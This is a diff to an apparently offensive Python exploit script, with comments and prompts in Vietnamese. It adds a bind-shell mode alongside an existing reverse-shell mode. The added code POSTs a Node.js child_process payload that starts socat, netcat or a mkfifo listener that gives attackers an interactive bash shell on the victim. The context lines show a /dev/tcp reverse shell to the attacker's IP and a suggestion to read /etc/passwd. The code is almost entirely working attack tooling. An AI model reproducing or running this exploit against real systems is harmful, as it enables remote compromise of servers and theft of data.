@@ -178,6 +178,9 @@ def mode_shell(target, attacker_addr, timeout=15, shell_binary="/bin/bash"):
     print(f"    nc -lvnp {port}", flush=True)
     print(f"    hoặc  socat -d -d TCP-LISTEN:{port},fork EXEC:pty,stderr", flush=True)
     print()
+    print("[i] Nếu victim không route được về IP này (mạng khác VLAN),", flush=True)
+    print("    dùng --bindshell thay thế (victim nghe port, attacker connect vào).", flush=True)
+    print()
     input("Nhấn Enter khi đã mở listener để gửi payload... ")
     revcmd = f"bash -i >& /dev/tcp/{ip}/{port} 0>&1"
     prefix = (
@@ -192,6 +195,43 @@ def mode_shell(target, attacker_addr, timeout=15, shell_binary="/bin/bash"):
     do_post(target, prefix, timeout=timeout)
     print()
     print("[*] Listener `nc -lvnp " + str(port) + "` sẽ connect back.", flush=True)
+    print("[*] Interactive shell: whoami / id / cat /etc/passwd...", flush=True)
+
+
+def mode_bindshell(target, port, timeout=20, shell_binary="/bin/bash", bind_ip="0.0.0.0"):
+    """Bind shell: victim mở listener trên port, attacker Kali connect vào.
+
+    Dùng khi mạng victim không route ngược về máy attacker (reverse shell fail).
+    """
+    print("=" * 70, flush=True)
+    print("BIND SHELL — victim mở listener, attacker connect vào", flush=True)
+    print("=" * 70, flush=True)
+    print(f"[*] Victim sẽ nghe port : {port} (bind {bind_ip})", flush=True)
+    print(f"[*] Attacker connect    : nc <victim-ip> {port}", flush=True)
+    print()
+    bindcmd = (
+        "for i in 1 2 3; do "
+        "command -v socat >/dev/null && { nohup socat TCP-LISTEN:%d,reuseaddr,fork EXEC:/bin/bash -i >/dev/null 2>&1 & break; }; "
+        "command -v nc >/dev/null && { nohup nc -l -p %d -e /bin/bash >/dev/null 2>&1 & break; }; "
+        "break; done; echo BIND_DONE"
+    ) % (port, port)
+    fifocmd = (
+        "f=/tmp/.bk%d; mkfifo $f; "
+        "nohup bash -i 2>&1 < $f | nc -l -p %d > $f & echo BIND_DONE" % (port, port)
+    )
+    prefix = (
+        "(function(){"
+        "var cp=process.mainModule.require('child_process');"
+        "var c=" + json.dumps(bindcmd + " ; " + fifocmd) + ";"
+        "console.log('__EXEC_CMD__: bind shell on port %d');" % port +
+        "try { cp.execSync(c,{encoding:'utf8',timeout:15000,shell:'/bin/bash'}); } "
+        "catch(e) { console.log('bind err: '+e.message); }"
+        "})();//"
+    )
+    print(f"[*] POST bind-shell payload (victim sẽ nghe :{port})...", flush=True)
+    do_post(target, prefix, timeout=timeout)
+    print()
+    print(f"[*] Trên máy attacker:  nc <victim-ip> {port}", flush=True)
     print("[*] Interactive shell: whoami / id / cat /etc/passwd...", flush=True)
 
 
@@ -237,6 +277,8 @@ def main():
     ap.add_argument("--recon", action="store_true", help="GET target để check app type")
     ap.add_argument("--cmd", help="lệnh shell muốn chạy (không interactive)")
     ap.add_argument("--shell", metavar="IP:PORT", help="Reverse shell tới attacker, ví dụ 10.1.60.2:4444")
+    ap.add_argument("--bindshell", metavar="PORT", type=int,
+                    help="Bind shell: victim nghe PORT, attacker nc vào. Dùng khi victim không route ngược về attacker")
     ap.add_argument("--shell-bin", default="/bin/bash", help="shell path (default /bin/bash)")
     ap.add_argument("--es", action="store_true", help="chế độ query Elastic (dùng --kw)")
     ap.add_argument("--kw", help="keyword để query Elastic")
@@ -262,6 +304,10 @@ def main():
 
     if args.shell:
         mode_shell(args.target, args.shell, args.timeout, args.shell_bin)
+        return
+
+    if args.bindshell:
+        mode_bindshell(args.target, args.bindshell, args.timeout, args.shell_bin)
         return
 
     if args.cmd:
